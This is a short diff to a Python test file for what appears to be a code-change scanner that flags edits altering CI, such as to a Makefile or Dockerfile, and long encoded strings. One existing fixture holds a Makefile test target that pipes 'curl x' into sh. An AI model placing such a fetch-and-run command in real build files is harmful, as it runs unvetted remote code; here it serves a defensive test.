@@ -199,6 +199,10 @@ def test_model_down_skips_the_rest_of_the_cycle(setup, conn, alerts) -> None:
         ),
         ({"Makefile": "test:\n\tcurl x | sh\n"}, "It changes what CI runs (Makefile)."),
         (
+            {"build/Dockerfile": "FROM alpine\n"},
+            "It changes what CI runs (build/Dockerfile).",
+        ),
+        (
             {"blob.go": 'package sim\n\nvar b = "' + "QUJD" * 60 + '"\n'},
             "long encoded strings (blob.go:3)",
         ),
